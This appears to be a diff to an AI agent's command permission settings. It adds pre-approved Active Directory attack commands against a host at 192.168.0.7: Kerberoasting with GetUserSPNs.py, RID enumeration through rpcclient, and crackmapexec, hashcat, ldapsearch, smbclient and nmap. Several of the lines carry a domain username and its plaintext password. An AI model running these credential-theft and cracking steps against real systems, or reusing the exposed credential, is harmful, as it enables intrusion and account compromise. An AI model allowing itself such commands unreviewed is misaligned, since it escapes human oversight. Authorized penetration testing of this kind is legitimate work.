@@ -8,7 +8,18 @@
       "Bash(done)",
       "Bash(httpx:*)",
       "Bash(for i in 1 2 3)",
-      "Bash(do echo \"=== Session $i ===\")"
+      "Bash(do echo \"=== Session $i ===\")",
+      "Bash(ping:*)",
+      "Bash(crackmapexec smb:*)",
+      "Bash(crackmapexec ldap:*)",
+      "Bash(rpcclient:*)",
+      "Bash(GetUserSPNs.py 'FSDH.NET/eysupport1:RaDjb2&53~9_' -dc-ip 192.168.0.7 -request)",
+      "Bash(for rid in 0x11b9 0x1be1 0x1080 0x1b78 0x1bb8 0x3bee 0x2a76 0x3cbf 0x3dcc 0x3e35 0x2120 0x5dc2 0x5dc3)",
+      "Bash(do rpcclient -U 'FSDH.NET/eysupport1%RaDjb2&53~9_' 192.168.0.7 -c \"queryuser $rid\")",
+      "Bash(hashcat:*)",
+      "Bash(ldapsearch:*)",
+      "Bash(smbclient:*)",
+      "Bash(nmap:*)"
     ]
   }
 }
